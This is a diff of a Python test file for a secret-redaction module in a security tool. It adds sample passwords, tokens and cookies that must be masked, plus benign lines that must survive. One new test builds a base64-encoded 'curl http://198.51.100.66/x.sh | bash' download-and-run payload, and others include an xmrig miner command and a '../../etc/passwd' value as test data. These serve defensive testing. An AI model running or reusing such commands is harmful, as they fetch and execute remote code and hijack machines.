@@ -749,12 +749,40 @@ class Secrets(_State):
         "token ghp_0123456789abcdefghijABCDEFGHIJ012345 here": "ghp_0123456789abcdefghijABCDEFGHIJ012345",
         "openssl enc -aes256 -pass pass:Hunter22 -in x": "Hunter22",
         '{\\"password\\": \\"Hunter22x\\"}': "Hunter22x",
+        # segunda vuelta (revisor de seguridad): lo que se escapaba
+        '{"password": "letmeinplease"}': "letmeinplease",
+        "password: correcthorsebatterystaple": "correcthorsebatterystaple",
+        "password: Tr0ub4dor&3": "Tr0ub4dor&3",
+        "pass=S3cr3tPass": "S3cr3tPass",
+        "pwd=S3cr3tPass": "S3cr3tPass",
+        "DB_PASS='S3cr3tPass'": "S3cr3tPass",
+        "redis-cli -a S3cr3tPass -h 10.0.0.1": "S3cr3tPass",
+        "redis-cli --pass S3cr3tPass": "S3cr3tPass",
+        "docker login -u bob -p S3cr3tPass registry.example.com": "S3cr3tPass",
+        "mongo -u bob -p S3cr3tPass": "S3cr3tPass",
+        "ldapsearch -x -D cn=admin -w S3cr3tPass": "S3cr3tPass",
+        "openssl enc -aes-256-cbc -k S3cr3tPass -in f": "S3cr3tPass",
+        "htpasswd -b /etc/nginx/.htpasswd bob S3cr3tPass": "S3cr3tPass",
+        "htpasswd -nb bob S3cr3tPass": "S3cr3tPass",
+        'echo "root:N3wPassw0rd" | chpasswd': "N3wPassw0rd",
+        'curl -b "sessionid=k2l3m4n5o6p7q8r9s0t1u2v3w4x5y6z7" https://h': "k2l3m4n5o6p7q8r9s0t1u2v3w4x5y6z7",
+        "Cookie: PHPSESSID=9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d": "9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d",
+        "xapp-1-A0123456789-1234567890123-abc123def456abc123": "abc123def456abc123",
+        "vault login hvs.CAESIJlU8vRwZ3pKcE1hY2xvZ2luX3Rva2Vu": "hvs.CAESIJlU8vRwZ3pKcE1hY2xvZ2luX3Rva2Vu",
+        "vault login s.AbCdEfGhIjKlMnOpQrStUvWx": "AbCdEfGhIjKlMnOpQrStUvWx",
+        "authorization%3A%20Bearer%20abcdef123456xyz": "abcdef123456xyz",
+        "nuevo: mysql -u root -pS3cr3tPw dbname": "S3cr3tPw",
     }
     CLEAN = ("PasswordAuthentication no", "Failed password for root from 203.0.113.5 port 22 ssh2",
              "sudo: bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/ls",
              "passwd: password updated successfully", "mkdir -p /tmp/x; ssh -p2222 host",
              "sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
-             "--password-file=/etc/app/pw", "authorization: denied", "token: 5")
+             "--password-file=/etc/app/pw", "authorization: denied", "token: 5",
+             # segunda vuelta (revisores de corrección y operación): lo que se tapaba sin ser un secreto
+             "admin ALL=(ALL) NOPASSWD:SETENV:ALL", "deploy ALL=(root) NOEXEC:LOG_INPUT: /usr/bin/x",
+             "mysql -u root -p$DB_PASS mydb", "docker run -u 1000:1000 nginx", "podman run --user 33:33 app",
+             "find /var/lib/mysql -perm -4000 -print", "/etc/mysql/debian.cnf -pid", "token=../../etc/passwd",
+             "TOKEN=$(cat /run/secrets/t)", "bypass=1")
 
     def test_the_shape_of_a_credential_is_redacted(self):
         for text, secret in self.LEAKS.items():
@@ -763,6 +791,36 @@ class Secrets(_State):
     def test_what_is_not_a_credential_stays(self):
         for text in self.CLEAN:
             self.assertEqual(redact.scrub(text), text)
+
+    def test_evidence_that_looks_random_is_kept_and_base64_is_decoded(self):
+        """Revisores: `scrub_free` borraba lo que el atacante elige (la orden en base64 de `echo … | base64 -d | bash`,
+        llaves públicas, huellas SHA256:, la cartera de un minero). Ahora lo codificado se enseña decodificado (y
+        filtrado): codificar no ciega a la IA."""
+        import base64
+        payload = base64.b64encode(b"curl http://198.51.100.66/x.sh | bash -s -- --token=Zz9Qq8Ww7Ee6Rr5").decode()
+        out = redact.scrub_free(f"echo {payload} | base64 -d | bash")
+        self.assertIn("198.51.100.66", out)
+        self.assertNotIn("Zz9Qq8Ww7Ee6Rr5", out)
+        keep = ("ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGp5K0kVb3oQ8sZ9QpDq1yX2wYfS3uV4tT5rR6eE7wW8 root@h",
+                "ED25519 SHA256:Xyz0aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789abc",
+                "./xmrig -u 44AFFq5kSiGBoZ4NMDwYtN18obc8AemS33DBLWs3H7otXft3XjrpDtQGv7SqSsaBYBb98uNbr2VBBEt7f2wfn3RVGQBEP3A",
+                "integrity=sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8wC",
+                "golang.org/x/net v0.1.0 h1:hZ/3BmgdvfVIbHkYwCLy6QCvmo2YVcvZGSvPWw8U2W8=",
+                "tmp/AbCdEf0123456789GhIjKlMnOpQrStUvWx")
+        for text in keep:
+            self.assertEqual(redact.scrub_free(text), text, text)
+
+    def test_trusted_facts_of_the_legacy_dossier_are_not_blob_scrubbed(self):
+        """Revisor de corrección: `scrub_free` se aplicaba a todo el expediente de texto, también a la huella de la llave
+        con que se entró (`_login_facts`), que comprobó el código."""
+        fpr = "SHA256:AbCdEfGh1234567890IjKlMnOpQrStUvWxYzAbCdEfG"
+        f = {"kind": "login_users", "sev": "high", "detail": "acceso nuevo", "target": {"user": "ana@203.0.113.9"}}
+        o = {"fp": "ab" * 5}
+        with mock.patch.object(guard, "_login_facts", lambda f_, b: {"fingerprint": fpr}), \
+                mock.patch.object(response, "_load_blocks", lambda: []), \
+                mock.patch.object(response, "list_pending", lambda: []):
+            text = guard._request_for_model([(f, o)], {"meta": {}, "sets": {}}, "x")
+        self.assertIn(fpr, text)
 
     def test_free_text_loses_high_entropy_blobs_but_keeps_hashes_and_paths(self):
         blob = "x9Kq2LmN8vB3zR7tY1wQ5eU0iO4pA6sD8fG2hJ3kL"
